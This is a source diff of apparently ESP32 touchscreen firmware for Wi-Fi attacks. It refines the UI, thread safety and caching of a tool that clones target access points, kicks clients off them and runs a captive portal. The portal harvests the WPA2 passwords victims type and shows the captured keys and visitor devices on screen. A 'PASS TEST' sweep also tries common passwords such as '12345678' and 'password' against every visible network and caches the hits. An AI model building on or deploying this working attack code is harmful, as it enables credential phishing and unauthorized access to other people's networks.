@@ -7,6 +7,7 @@
 #include <WebServer.h>
 #include <DNSServer.h>
 #include <Preferences.h>
+#include <atomic>
 #include <functional>
 #include <esp_mac.h>
 #include <esp_idf_version.h>
@@ -83,45 +84,27 @@ bool ssActive(UI &ui, uint32_t ms = 8) {
 bool ssJustWoke(UI &ui) {
   if (!ui.screensaverJustWoke()) return false;
   ui.waitRelease(500);
+  ui.touch().clearLatch();
   return true;
 }
 
-enum { SS_WAIT_BACK = 0, SS_WAIT_TAP = 1, SS_WAIT_WOKE = 2 };
-
-int ssWaitTap(UI &ui, int &x, int &y, bool allowBoot = true) {
-  uint32_t held = millis();
-  while (ui.touch().pressed() && millis() - held < 500) delay(10);
-  ui.touch().clearLatch();
-  for (;;) {
-    if (ssActive(ui, 8)) continue;
-    if (ssJustWoke(ui)) return SS_WAIT_WOKE;
-    if (allowBoot && digitalRead(0) == LOW) {
-      delay(25);
-      if (digitalRead(0) == LOW) {
-        waitBootRelease(1500);
-        return SS_WAIT_BACK;
-      }
-    }
-    int tx = 0, ty = 0;
-    if (ui.touch().takeTap(tx, ty)) {
-      ui.touch().clearLatch();
-      uint32_t rel = millis();
-      while (ui.touch().pressed() && millis() - rel < 1500) delay(8);
-      ui.touch().clearLatch();
-      x = tx;
-      y = ty;
-      return ui.isBack(tx, ty) ? SS_WAIT_BACK : SS_WAIT_TAP;
-    }
-    delay(8);
-  }
-}
+enum { SS_WAIT_BACK = 0, SS_WAIT_TAP = 1 };
 
 template <typename F>
 int ssWaitTapDraw(UI &ui, int &x, int &y, bool allowBoot, F redraw) {
   for (;;) {
-    int r = ssWaitTap(ui, x, y, allowBoot);
-    if (r != SS_WAIT_WOKE) return r;
-    redraw();
+    int tx = 0, ty = 0;
+    if (ui.waitTap(tx, ty, allowBoot)) {
+      x = tx;
+      y = ty;
+      return ui.isBack(tx, ty) ? SS_WAIT_BACK : SS_WAIT_TAP;
+    }
+    if (ui.screensaverJustWoke()) {
+      ui.touch().clearLatch();
+      redraw();
+      continue;
+    }
+    return SS_WAIT_BACK;
   }
 }
 
@@ -347,9 +330,7 @@ int selectNetwork(UI &ui, Net *nets, int n, const char *title) {
   if (visible < 1) visible = 1;
   int first = 0;
 
-  for (;;) {
-    if (ssActive(ui)) continue;
-    if (ssJustWoke(ui)) continue;
+  auto drawList = [&]() {
     t.fillScreen(C_BG);
     ui.header(title, true);
 
@@ -390,19 +371,19 @@ int selectNetwork(UI &ui, Net *nets, int n, const char *title) {
     }
 
     ui.footer("2.4G ONLY   < / BOOT = BACK   TAP = TARGET");
+  };
 
-    int x, y;
-    int wr = ssWaitTap(ui, x, y, true);
-    if (wr == SS_WAIT_WOKE) continue;
-    if (wr == SS_WAIT_BACK) return -1;
-    if (x < 48 && y < HEADER_H) return -1;
+  for (;;) {
+    drawList();
+    int x = 0, y = 0;
+    int wr = ssWaitTapDraw(ui, x, y, true, drawList);
+    if (wr != SS_WAIT_TAP) return -1;
 
     int listEnd = top + visible * rowH;
-    bool arrowX = (x >= W - 27 && x <= W - 11);
-    if (arrowX && first > 0 && y >= top && y <= top + 10) { first--; continue; }
-    if (arrowX && first + visible < n && y >= listEnd - 12 && y <= listEnd - 2) {
-      first++;
-      continue;
+    bool arrowX = (x >= W - 32 && x <= W - 8);
+    if (arrowX && y >= top && y < listEnd) {
+      if (first > 0 && y <= top + 12) { first--; continue; }
+      if (first + visible < n && y >= listEnd - 14) { first++; continue; }
     }
 
     if (y >= top && y < listEnd) {
@@ -457,7 +438,7 @@ uint8_t gJoinedMac[8][6];
 volatile int gJoinedCount = 0;
 uint8_t gCloneMac[6];
 uint8_t gOwnApMac[6];   // our own AP BSSID: never learn/kick it as a target
-volatile bool gAssocPending = false;
+std::atomic<bool> gAssocPending{false};
 // Short per-MAC guard set by assoc/auth frames seen in the ISR. A phone that
 // is mid-handshake toward the clone must not be kicked even before the
 // softAP station list catches up (an exact-BSSID clone shares the target MAC,
@@ -522,6 +503,7 @@ uint8_t gRecentJoinMac[8][6];
 volatile uint32_t gRecentJoinUntil[8] = {0};
 
 static void cacheJoined(const wifi_sta_list_t &st) {
+  portENTER_CRITICAL(&gSniffMux);
   int n = st.num;
   if (n > 8) n = 8;
   uint32_t now = millis();
@@ -545,26 +527,36 @@ static void cacheJoined(const wifi_sta_list_t &st) {
     gRecentJoinUntil[slot] = now + JOIN_GRACE_MS;
   }
   gJoinedCount = n;
+  portEXIT_CRITICAL(&gSniffMux);
 }
 
 static bool isJoined(const uint8_t *mac) {
+  bool hit = false;
+  portENTER_CRITICAL(&gSniffMux);
   for (int i = 0; i < gJoinedCount; i++)
-    if (memcmp(gJoinedMac[i], mac, 6) == 0) return true;
-  uint32_t now = millis();
-  for (int i = 0; i < 8; i++) {
-    if (gRecentJoinUntil[i] && (int32_t)(gRecentJoinUntil[i] - now) > 0 &&
-        memcmp(gRecentJoinMac[i], mac, 6) == 0)
-      return true;
+    if (memcmp(gJoinedMac[i], mac, 6) == 0) { hit = true; break; }
+  if (!hit) {
+    uint32_t now = millis();
+    for (int i = 0; i < 8; i++) {
+      if (gRecentJoinUntil[i] && (int32_t)(gRecentJoinUntil[i] - now) > 0 &&
+          memcmp(gRecentJoinMac[i], mac, 6) == 0) { hit = true; break; }
+    }
   }
-  return false;
+  portEXIT_CRITICAL(&gSniffMux);
+  return hit;
 }
 
 static bool anyRecentJoined() {
+  bool hit = false;
+  portENTER_CRITICAL(&gSniffMux);
   uint32_t now = millis();
   for (int i = 0; i < 8; i++)
-    if (gRecentJoinUntil[i] && (int32_t)(gRecentJoinUntil[i] - now) > 0)
-      return true;
-  return false;
+    if (gRecentJoinUntil[i] && (int32_t)(gRecentJoinUntil[i] - now) > 0) {
+      hit = true;
+      break;
+    }
+  portEXIT_CRITICAL(&gSniffMux);
+  return hit;
 }
 struct ApEntry {
   uint8_t bssid[6];
@@ -613,12 +605,16 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
 
   // A client is already associated to the clone: skip the expensive victim
   // scan and beacon learning, but still guard assoc/auth toward our BSSID.
-  if (gJoinedCount > 0) {
+  bool joinedAny = false;
+  portENTER_CRITICAL(&gSniffMux);
+  joinedAny = gJoinedCount > 0;
+  portEXIT_CRITICAL(&gSniffMux);
+  if (joinedAny) {
     if (typ == 0 && gSniffFilter && gCloneMac[0]) {
       uint8_t st = (fc >> 4) & 0x0F;
       if ((st == 0 || st == 2 || st == 11) &&
           memcmp(a1, gCloneMac, 6) == 0 && !(a2[0] & 0x01)) {
-        gAssocPending = true;
+        gAssocPending.store(true, std::memory_order_release);
         noteJoinGuard(a2, millis(), JOIN_GUARD_MS);
       }
     }
@@ -652,7 +648,7 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
         // exact-BSSID clone it could be a phone reconnecting to the real AP;
         // guarding those would keep broadcast deauth suppressed forever.
         if (cloneDistinct && gCloneMac[0] && memcmp(ap, gCloneMac, 6) == 0) {
-          gAssocPending = true;
+          gAssocPending.store(true, std::memory_order_release);
           noteJoinGuard(cl, millis(), JOIN_GUARD_MS);
         }
       }
@@ -665,7 +661,7 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
       // the phone's assoc/auth shares the target BSSID, so it looks like real
       // AP traffic, but protecting just that STA lets it finish the join.
       if (!(a2[0] & 0x01)) {
-        gAssocPending = true;
+        gAssocPending.store(true, std::memory_order_release);
         noteJoinGuard(a2, millis(), JOIN_GUARD_MS);
       }
       if (st == 11) return;
@@ -741,7 +737,7 @@ void startClientSniff(bool filter, const uint8_t *ap, uint8_t ch) {
   for (int i = 0; i < JOIN_GUARD_MAX; i++) gGuardUntil[i] = 0;
   for (int i = 0; i < 8; i++) gRecentJoinUntil[i] = 0;
   portEXIT_CRITICAL(&gSniffMux);
-  gAssocPending = false;
+  gAssocPending.store(false, std::memory_order_release);
   gSniffFilter = filter;
   if (ap) memcpy(gSniffAp, ap, 6);
   gSniffCh = ch;
@@ -764,7 +760,7 @@ void stopClientSniff() {
   for (int i = 0; i < JOIN_GUARD_MAX; i++) gGuardUntil[i] = 0;
   for (int i = 0; i < 8; i++) gRecentJoinUntil[i] = 0;
   portEXIT_CRITICAL(&gSniffMux);
-  gAssocPending = false;
+  gAssocPending.store(false, std::memory_order_release);
 }
 
 int copyClients(ClientInfo *out, int maxN) {
@@ -2408,10 +2404,13 @@ static bool validWpa2Key(const String &k) {
   return true;
 }
 
-// Session capture rail: newest first, four rows, RAM only. The dashboard
+// Session capture rail: newest first, RAM only, 12 entries. The dashboard
 // portal in webui.cpp feeds the same rail so a key typed into the phone UI
-// shows up on this screen immediately.
-static String gRailSsid[4], gRailPass[4];
+// shows up on this screen immediately. The portal merges these with device
+// visits into a scrollable right rail.
+static const int kRailCap = 12;
+static String gRailSsid[kRailCap], gRailPass[kRailCap];
+static uint32_t gRailAt[kRailCap] = {0};
 static int gRailCount = 0;
 
 int railNewest(char *ssid, size_t sl, char *pass, size_t pl) {
@@ -2422,21 +2421,24 @@ int railNewest(char *ssid, size_t sl, char *pass, size_t pl) {
 }
 
 void railClear() {
-  for (int i = 0; i < 4; i++) {
+  for (int i = 0; i < kRailCap; i++) {
     gRailSsid[i] = "";
     gRailPass[i] = "";
+    gRailAt[i] = 0;
   }
   gRailCount = 0;
 }
 
 void railPush(const char *ssid, const char *pass) {
-  for (int i = 3; i > 0; --i) {
+  for (int i = kRailCap - 1; i > 0; --i) {
     gRailSsid[i] = gRailSsid[i - 1];
     gRailPass[i] = gRailPass[i - 1];
+    gRailAt[i] = gRailAt[i - 1];
   }
   gRailSsid[0] = ssid;
   gRailPass[0] = pass;
-  if (gRailCount < 4) gRailCount++;
+  gRailAt[0] = millis();
+  if (gRailCount < kRailCap) gRailCount++;
 }
 
 // Stop the DHCP server, point DNS at the portal, restart. Logs failures and
@@ -2795,7 +2797,7 @@ void portalTest(UI &ui) {
     return;
   }
   memcpy(gCloneMac, apMacNow, 6);
-  gAssocPending = false;
+  gAssocPending.store(false, std::memory_order_release);
   esp_netif_dns_info_t origPortalDns = {};
   uint8_t origPortalDnsEn = 1;
   bool origPortalDnsSaved = false;
@@ -3104,7 +3106,14 @@ void portalTest(UI &ui) {
 
    public:
     FastWebServer(uint16_t port) : WebServer(port) {}
-    ~FastWebServer() { freeReqBuf(); }
+    ~FastWebServer() override { freeReqBuf(); }
+    void close() override {
+      freeReqBuf();
+      _currentClient = WiFiClient();
+      _currentUpload.reset();
+      _currentRaw.reset();
+      WebServer::close();
+    }
 
     size_t _currentClientWrite(const char *b, size_t l) override {
       return txBounded((const uint8_t *)b, l);
@@ -3618,6 +3627,43 @@ void portalTest(UI &ui) {
     return true;
   };
 
+  // Right rail: captures + device visits merged newest-first, 5 rows visible,
+  // scrolls by tapping the rail when the feed holds more than 5 entries.
+  const int kRailRows = 5;
+  const int kRailTop = 62;
+  const int kRailNewTop = 102;   // feed starts below the NEW PASS card
+  const int kRailRowH = 28;
+  int railFirst = 0;
+  int railTotal = 0;
+  struct RailRow {
+    uint8_t kind;   // 0 capture, 1 visitor
+    uint32_t at;
+    int idx;
+  };
+  auto buildRail = [&](RailRow *out, int maxN) -> int {
+    static RailRow tmp[18];   // single-threaded: save loop stack
+    int n = 0;
+    for (int i = 0; i < gRailCount && n < 18; i++) {
+      if (i == 0) continue;   // newest capture has its own card on top
+      tmp[n].kind = 0; tmp[n].at = gRailAt[i]; tmp[n].idx = i; n++;
+    }
+    for (int i = 0; i < visitorCount && n < 18; i++) {
+      tmp[n].kind = 1; tmp[n].at = visitors[i].last; tmp[n].idx = i; n++;
+    }
+    for (int i = 1; i < n; i++) {   // insertion sort, newest first
+      RailRow k = tmp[i];
+      int j = i - 1;
+      while (j >= 0 && (int32_t)(tmp[j].at - k.at) < 0) {
+        tmp[j + 1] = tmp[j];
+        j--;
+      }
+      tmp[j + 1] = k;
+    }
+    if (n > maxN) n = maxN;
+    memcpy(out, tmp, sizeof(RailRow) * n);
+    return n;
+  };
+
   bool stop = false;
   bool bootLowSeen = false;
   uint32_t bootLowAt = 0;
@@ -3642,6 +3688,7 @@ void portalTest(UI &ui) {
   };
   int stopPhase = 0;   // 0 idle, 1 down in zone, 2 down canceled
   bool stopEligible = false;
+  bool railHeld = false;
   uint32_t stopDownAt = 0;
   int stopDownX = 0, stopDownY = 0;
   const char *kStopHint = "X/STOP TAP=STOP  BOOT HOLD=STOP";
@@ -3668,6 +3715,22 @@ void portalTest(UI &ui) {
     int sx = 0, sy = 0;
     bool down = ui.touch().read(sx, sy);
     if (down) {
+      if (!railHeld) {
+        railHeld = true;
+        if (stopPhase == 0 && !inStopZone(sx, sy) && sx >= 172) {
+          bool hasNew = gRailCount > 0;
+          int railRows = hasNew ? kRailRows - 1 : kRailRows;
+          int railTop = hasNew ? kRailNewTop : kRailTop;
+          if (railTotal > railRows) {
+            if (sy < railTop + (railRows * kRailRowH) / 2) {
+              if (railFirst > 0) railFirst--;
+            } else if (railFirst + railRows < railTotal) {
+              railFirst++;
+            }
+            lastDraw = 0;   // force redraw with the new scroll offset
+          }
+        }
+      }
       if (stopPhase == 0) {
         if (inStopZone(sx, sy)) {
           stopPhase = 1;
@@ -3688,6 +3751,7 @@ void portalTest(UI &ui) {
         }
       }
     } else {
+      railHeld = false;
       if (stopPhase == 1 && stopEligible) {
         Serial.println("[PORTAL] exit header-tap");
         Serial.println("[PORTAL] exit reason=header-tap");
@@ -3748,7 +3812,7 @@ void portalTest(UI &ui) {
           lastZero = millis();
           if (zeroPolls < 4) zeroPolls++;
         }
-        gAssocPending = false;   // informational latch only; never pauses kicks
+        gAssocPending.store(false, std::memory_order_release);   // informational latch only; never pauses kicks
         kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
       }
     }
@@ -3856,6 +3920,7 @@ void portalTest(UI &ui) {
 
     if (!asleep && !ui.screensaverActive() &&
         (hits != lastHits || lastDraw == 0 || millis() - lastDraw > 1200)) {
+      if (hits != lastHits) railFirst = 0;   // new capture: top of feed
       lastHits = hits;
       lastDraw = millis();
 
@@ -3922,57 +3987,120 @@ void portalTest(UI &ui) {
         t.drawString(mb, 12, 182, 1);
       }
 
-      // Right rail: captured keys, newest first, so they are visible while
-      // the engine reports KICKING or QUIET.
+      // ---- Right rail: NEW PASS card + scrollable merged feed ----
       t.drawFastVLine(170, 36, H - 36 - FOOTER_H - 4, C_GREEN_DIM);
+      RailRow rows[18];
+      railTotal = buildRail(rows, 18);
+      bool hasNew = gRailCount > 0;
+      int railRows = hasNew ? kRailRows - 1 : kRailRows;
+      int railTop = hasNew ? kRailNewTop : kRailTop;
+      if (railFirst > railTotal - railRows) railFirst = railTotal - railRows;
+      if (railFirst < 0) railFirst = 0;
       t.setTextColor(C_MUTED, C_BG);
-      t.drawString("CAPTURED", 178, 38, 1);
-      t.setTextColor(C_AMBER, C_BG);
-      char hbuf[8];
-      snprintf(hbuf, sizeof(hbuf), "%d", hits);
-      t.drawString(hbuf, 178, 46, 3);
-      if (gRailCount == 0) {
-        t.setTextColor(C_MUTED, C_BG);
-        t.drawString("waiting", 178, 78, 1);
-      } else {
-        for (int i = 0; i < gRailCount && i < 4; i++) {
-          int ry = 78 + i * 29;
-          char b1[40], b2[40];
-          ui.textFit(gRailSsid[i].c_str(), b1, sizeof(b1), 128, 1);
-          ui.textFit(gRailPass[i].c_str(), b2, sizeof(b2), 128, 1);
-          t.setTextColor(C_TEXT, C_BG);
-          t.drawString(b1, 178, ry, 1);
-          t.setTextColor(C_AMBER, C_BG);
-          t.drawString(b2, 178, ry + 11, 1);
+      snprintf(sbuf, sizeof(sbuf), "CAP %d  VIS %d", hits, visitorCount);
+      t.drawString(sbuf, 176, 38, 1);
+      if (railTotal > railRows) {
+        t.setTextColor(C_AMBER, C_BG);
+        char pg[14];
+        int lastRow = min(railFirst + railRows, railTotal);
+        snprintf(pg, sizeof(pg), "%d-%d/%d", railFirst + 1, lastRow, railTotal);
+        t.setTextDatum(TR_DATUM);
+        t.drawString(pg, W - 6, 38, 1);
+        t.setTextDatum(TL_DATUM);
+      }
+      if (hasNew) {
+        // Newest captured secret, pinned above the feed so scrolling never
+        // hides it.
+        char nm[96], l1[48], l2[48];
+        const int cardX = 172, cardY = 46, cardW = W - 174, cardH = 54;
+        const int passW = W - 182;
+        t.fillRect(cardX, cardY, cardW, cardH, C_PANEL2);
+        t.drawRect(cardX, cardY, cardW, cardH, C_AMBER);
+        t.setTextColor(C_AMBER, C_PANEL2);
+        t.drawString("NEW PASS", 176, 48, 1);
+        ui.textFit(gRailSsid[0].c_str(), l1, sizeof(l1), 134, 1);
+        t.setTextColor(C_MUTED, C_PANEL2);
+        t.drawString(l1, 176, 56, 1);
+        snprintf(nm, sizeof(nm), "%s", gRailPass[0].c_str());
+        int plen = (int)strlen(nm);
+        l1[0] = 0;
+        l2[0] = 0;
+        int ci = 0;
+        for (; ci < plen && ci < 21; ci++) {
+          l1[ci] = nm[ci];
+          l1[ci + 1] = 0;
+          if (t.textWidth(l1, 2) > passW) { l1[ci] = 0; break; }
+        }
+        if (ci < plen) {
+          int cj = 0;
+          for (; ci + cj < plen && cj < 20; cj++) {
+            l2[cj] = nm[ci + cj];
+            l2[cj + 1] = 0;
+            if (t.textWidth(l2, 2) > passW) { l2[cj] = 0; break; }
+          }
+          if (ci + cj < plen) {   // overflow: fit ".." in the remaining width
+            while (cj > 0) {
+              l2[cj] = '.';
+              l2[cj + 1] = '.';
+              l2[cj + 2] = 0;
+              if (t.textWidth(l2, 2) <= passW) break;
+              cj--;
+            }
+            if (cj == 0) { l2[0] = '.'; l2[1] = '.'; l2[2] = 0; }
+          }
+        }
+        t.setTextColor(C_GOOD, C_PANEL2);
+        t.drawString(l1, 176, 65, 2);
+        if (l2[0]) t.drawString(l2, 176, 82, 2);
+      }
+      static const char *osName[] = {"?", "ANDROID", "IOS", "WINDOWS",
+                                     "MAC", "LINUX"};
+      int rowW = hasNew ? 130 : 134;
+      for (int i = 0; i < railRows && railFirst + i < railTotal; i++) {
+        const RailRow &rr = rows[railFirst + i];
+        int ry = railTop + i * kRailRowH;
+        uint16_t bg = (i & 1) ? C_PANEL : C_BG;
+        t.fillRect(172, ry, W - 172, kRailRowH - 1, bg);
+        char b1[44], b2[44];
+        if (rr.kind == 0) {
+          ui.textFit(gRailSsid[rr.idx].c_str(), b1, sizeof(b1), rowW, 1);
+          ui.textFit(gRailPass[rr.idx].c_str(), b2, sizeof(b2), rowW, 1);
+          t.setTextColor(C_TEXT, bg);
+          t.drawString(b1, 176, ry + 3, 1);
+          t.setTextColor(C_AMBER, bg);
+          t.drawString(b2, 176, ry + 14, 1);
+        } else {
+          const auto &v = visitors[rr.idx];
+          uint8_t *o = (uint8_t *)&v.ip;
+          uint8_t os = v.os < 6 ? v.os : 0;
+          snprintf(b1, sizeof(b1), "%u.%u.%u.%u %s", o[0], o[1], o[2], o[3],
+                   osName[os]);
+          ui.textFit(b1, b2, sizeof(b2), rowW, 1);
+          t.setTextColor(C_GREEN, bg);
+          t.drawString(b2, 176, ry + 3, 1);
+          bool live = (millis() - v.last) < 12000;
+          const char *st = v.done ? "done" : (live ? "joined" : "seen");
+          snprintf(b1, sizeof(b1), "%s  %lus ago", st,
+                   (unsigned long)((millis() - v.last) / 1000));
+          t.setTextColor(v.done ? C_GOOD : (live ? C_AMBER : C_MUTED), bg);
+          t.drawString(b1, 176, ry + 14, 1);
         }
       }
-
-      // Bottom strip: live device or the last key.
-      t.setTextColor(C_MUTED, C_BG);
-      if (visitorCount > 0) {
-        static const char *osName[] = {"?", "ANDROID", "IOS", "WINDOWS",
-                                       "MAC", "LINUX"};
-        int vi = 0;
-        for (int i = 1; i < visitorCount; i++)
-          if ((int32_t)(visitors[i].last - visitors[vi].last) > 0) vi = i;
-        uint8_t *o = (uint8_t *)&visitors[vi].ip;
-        uint8_t os = visitors[vi].os < 6 ? visitors[vi].os : 0;
-        bool live = (millis() - visitors[vi].last) < 12000;
-        char vb[44];
-        snprintf(vb, sizeof(vb), "%u.%u.%u.%u %s %s", o[0], o[1], o[2], o[3],
-                 osName[os], live ? "JOINED" : "seen");
-        t.setTextColor(live ? C_GREEN : C_AMBER, C_BG);
-        t.drawString(vb, 12, 204, 1);
-      } else {
-        t.drawString("LAST", 12, 204, 1);
-        t.setTextColor(C_TEXT, C_BG);
-        char pbuf[56];
-        ui.textFit(lastPass.length() ? lastPass.c_str() : "-", pbuf,
-                   sizeof(pbuf), W - 60, 1);
-        t.drawString(pbuf, 46, 204, 1);
+      if (railTotal == 0 && !hasNew) {
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("waiting for a device...", 176, 68, 1);
+      }
+      if (railTotal > railRows) {
+        t.setTextColor(C_AMBER, C_BG);
+        int ax = W - 8;
+        if (railFirst > 0) t.drawString("^", ax, railTop + 2, 1);
+        if (railFirst + railRows < railTotal)
+          t.drawString("v", ax, railTop + (railRows - 1) * kRailRowH + 19, 1);
       }
 
-      ui.footer(kStopHint);
+      ui.footer(railTotal > railRows
+                    ? "RAIL SCROLL  X/STOP TAP=STOP"
+                    : kStopHint);
     }
 
     delay(2);
@@ -4019,14 +4147,233 @@ void portalTest(UI &ui) {
   }
 }
 
+const char *const kPtKeys[kPtKeyCount] = {
+    "12345678",  "123456789", "1234567890", "password",
+    "password1", "qwerty123", "11111111",   "00000000",
+    "admin123",  "1234abcd",  "12345678a",  "internet"};
+
+// Per-pair results live under cydpasstest/tft and cydpasstest/web as a
+// bounded comma-separated list of M/H + 8-hex FNV-1a(ssid|bssid|pass) tokens.
+// Each surface writes only its own key and reads both, so neither clobbers
+// the other while pairs found by one are reused by the other. FIFO trim keeps
+// each value at <= 3500 chars, under the 4000-byte NVS string limit.
+static const int kPtCacheMax = 3500;
+static String gPtCacheRaw;
+static String gPtCacheOther;
+static const char *gPtCacheSlot = nullptr;
+static bool gPtCacheDirty = false;
+
+static bool ptCacheBssidOk(const char *bkey) {
+  if (!bkey || strlen(bkey) != 12) return false;
+  for (int i = 0; i < 12; i++)
+    if (bkey[i] != '0') return true;
+  return false;
+}
+
+static void ptHashHex(const char *ssid, const char *bkey, const char *pass,
+                      char *out) {
+  uint32_t h = 2166136261u;
+  auto add = [&](uint8_t b) {
+    h ^= b;
+    h *= 16777619u;
+  };
+  for (const char *p = ssid; *p; p++) add((uint8_t)*p);
+  add(0xFF);
+  for (const char *p = bkey; *p; p++) add((uint8_t)*p);
+  add(0xFF);
+  for (const char *p = pass ? pass : ""; *p; p++) add((uint8_t)*p);
+  snprintf(out, 9, "%08lX", (unsigned long)h);
+}
+
+static int ptCacheScan(const String &raw, const char *suffix) {
+  int state = 0;
+  int st = 0;
+  while (st < (int)raw.length()) {
+    int en = raw.indexOf(',', st);
+    if (en < 0) en = raw.length();
+    if (en - st == 9 && (raw[st] == 'M' || raw[st] == 'H')) {
+      bool same = true;
+      for (int i = 0; i < 8; i++) {
+        if (raw[st + 1 + i] != suffix[i]) { same = false; break; }
+      }
+      if (same) {
+        if (raw[st] == 'H') return 2;
+        state = 1;
+      }
+    }
+    st = en + 1;
+  }
+  return state;
+}
+
+static int ptCacheState(const char *ssid, const char *bkey,
+                        const char *pass) {
+  if (!ptCacheBssidOk(bkey)) return 0;
+  char suffix[9];
+  ptHashHex(ssid, bkey, pass, suffix);
+  int s = ptCacheScan(gPtCacheRaw, suffix);
+  if (s == 2) return 2;
+  int o = ptCacheScan(gPtCacheOther, suffix);
+  return o > s ? o : s;
+}
+
+static void ptCacheTrim(String &s) {
+  while (s.length() > kPtCacheMax) {
+    int c = s.indexOf(',');
+    if (c < 0) { s = ""; break; }
+    s = s.substring(c + 1);
+  }
+}
+
+static String ptCacheWithoutHits(const String &in) {
+  String out;
+  bool first = true;
+  int st = 0;
+  while (st < (int)in.length()) {
+    int en = in.indexOf(',', st);
+    if (en < 0) en = in.length();
+    if (en > st) {
+      bool drop = (en - st == 9 && in[st] == 'H');
+      if (!drop) {
+        if (!first) out += ",";
+        first = false;
+        out += in.substring(st, en);
+      }
+    }
+    st = en + 1;
+  }
+  return out;
+}
+
+void ptCacheLoad(const char *surface) {
+  gPtCacheSlot = surface;
+  const char *other = strcmp(surface, "tft") == 0 ? "web" : "tft";
+  gPtCacheRaw = "";
+  gPtCacheOther = "";
+  gPtCacheDirty = false;
+  Preferences p;
+  if (p.begin("cydpasstest", true)) {
+    gPtCacheRaw = p.getString(surface, "");
+    gPtCacheOther = p.getString(other, "");
+    p.end();
+  }
+  ptCacheTrim(gPtCacheRaw);
+  ptCacheTrim(gPtCacheOther);
+}
+
+bool ptCacheClear() {
+  gPtCacheRaw = "";
+  gPtCacheOther = "";
+  gPtCacheDirty = false;
+  bool ok = true;
+  Preferences p;
+  if (p.begin("cydpasstest", false)) {
+    static const char *keys[] = {"tft", "web", "fail"};
+    for (int i = 0; i < 3; i++) {
+      if (p.isKey(keys[i]) && !p.remove(keys[i])) ok = false;
+    }
+    p.end();
+  } else {
+    ok = false;
+  }
+  return ok;
+}
+
+void ptCacheForgetHits() {
+  static const char *keys[] = {"tft", "web"};
+  Preferences p;
+  if (p.begin("cydpasstest", false)) {
+    for (int i = 0; i < 2; i++) {
+      if (!p.isKey(keys[i])) continue;
+      String old = p.getString(keys[i], "");
+      String now = ptCacheWithoutHits(old);
+      if (now != old) {
+        if (now.length() == 0 || p.putString(keys[i], now) != now.length())
+          p.remove(keys[i]);
+      }
+    }
+    p.end();
+  }
+  if (gPtCacheSlot) {
+    gPtCacheRaw = ptCacheWithoutHits(gPtCacheRaw);
+    gPtCacheOther = ptCacheWithoutHits(gPtCacheOther);
+  }
+}
+
+bool ptCacheHas(const char *ssid, const char *bkey, const char *pass) {
+  return ptCacheState(ssid, bkey, pass) > 0;
+}
+
+bool ptCacheIsHit(const char *ssid, const char *bkey, const char *pass) {
+  return ptCacheState(ssid, bkey, pass) == 2;
+}
+
+void ptCacheMark(const char *ssid, const char *bkey, const char *pass,
+                 bool hit) {
+  if (!ptCacheBssidOk(bkey)) return;
+  char suffix[9];
+  ptHashHex(ssid, bkey, pass, suffix);
+  char rec[10];
+  rec[0] = hit ? 'H' : 'M';
+  memcpy(rec + 1, suffix, 8);
+  rec[9] = 0;
+  String out;
+  bool first = true;
+  bool found = false;
+  int st = 0;
+  while (st < (int)gPtCacheRaw.length()) {
+    int en = gPtCacheRaw.indexOf(',', st);
+    if (en < 0) en = gPtCacheRaw.length();
+    if (en > st) {
+      bool same = false;
+      if (en - st == 9 && (gPtCacheRaw[st] == 'M' || gPtCacheRaw[st] == 'H')) {
+        same = true;
+        for (int i = 0; i < 8; i++) {
+          if (gPtCacheRaw[st + 1 + i] != suffix[i]) { same = false; break; }
+        }
+      }
+      if (same) {
+        if (found) { st = en + 1; continue; }
+        found = true;
+        if (gPtCacheRaw[st] == 'H' && !hit) {
+          rec[0] = 'H';
+        }
+      }
+      if (!first) out += ",";
+      first = false;
+      out += same ? String(rec) : gPtCacheRaw.substring(st, en);
+    }
+    st = en + 1;
+  }
+  if (!found) {
+    if (!first) out += ",";
+    out += rec;
+  }
+  ptCacheTrim(out);
+  if (out != gPtCacheRaw) {
+    gPtCacheRaw = out;
+    gPtCacheDirty = true;
+  }
+}
+
+void ptCacheFlush() {
+  if (!gPtCacheDirty || !gPtCacheSlot) return;
+  if (gPtCacheRaw.length() > kPtCacheMax) ptCacheTrim(gPtCacheRaw);
+  Preferences p;
+  if (!p.begin("cydpasstest", false)) return;
+  size_t n = p.putString(gPtCacheSlot, gPtCacheRaw);
+  p.end();
+  if (n == gPtCacheRaw.length()) gPtCacheDirty = false;
+}
+
 void credTest(UI &ui) {
   ui.screensaverReset();
   // Fast sweep: the five usual suspects against every visible AP.
   // 3800 ms per key with a 1200 ms early-fail grace when the AP rejects.
-  static const char *quickKeys[] = {"12345678", "123456789", "1234567890", "password", "11111111"};
-  const int keyCount = sizeof(quickKeys) / sizeof(quickKeys[0]);
+  static const int quickIdx[] = {0, 1, 2, 3, 6};
+  const int keyCount = sizeof(quickIdx) / sizeof(quickIdx[0]);
 
-  static const char *opts[] = {"RUN SWEEP", "CLEAR FAILED"};
+  static const char *opts[] = {"RUN SWEEP", "CLEAR CACHE"};
   int opt = ui.menu("PASS TEST", opts, 2, true);
   if (opt < 0) {
     ui.waitRelease(400);
@@ -4034,50 +4381,19 @@ void credTest(UI &ui) {
     WiFi.mode(WIFI_OFF);
     return;
   }
-  Preferences failPrefs;
-  String failed;
-  if (failPrefs.begin("cydpasstest", true)) {
-    failed = failPrefs.getString("fail", "");
-    failPrefs.end();
-  }
-  auto failHas = [&](const char *k) {
-    int st = 0;
-    while (st < (int)failed.length()) {
-      int en = failed.indexOf(',', st);
-      if (en < 0) en = failed.length();
-      if (failed.substring(st, en) == k) return true;
-      st = en + 1;
-    }
-    return false;
-  };
-  auto failAdd = [&](const char *k) {
-    if (failHas(k)) return;
-    if (failed.length()) failed += ",";
-    failed += k;
-    while (failed.length() > 400) {
-      int c = failed.indexOf(',');
-      if (c < 0) { failed = ""; break; }
-      failed = failed.substring(c + 1);
-    }
-    if (failPrefs.begin("cydpasstest", false)) {
-      failPrefs.putString("fail", failed);
-      failPrefs.end();
-    }
-  };
   if (opt == 1) {
-    if (failPrefs.begin("cydpasstest", false)) {
-      failPrefs.remove("fail");
-      failPrefs.end();
-    }
+    bool cleared = ptCacheClear();
     TFT_eSPI &ft = ui.tft();
     auto drawCleared = [&]() {
       ft.fillScreen(C_BG);
       ui.header("PASS TEST", true);
       ft.setTextDatum(TL_DATUM);
-      ft.setTextColor(C_GOOD, C_BG);
-      ft.drawString("failed list cleared", 12, 60, 2);
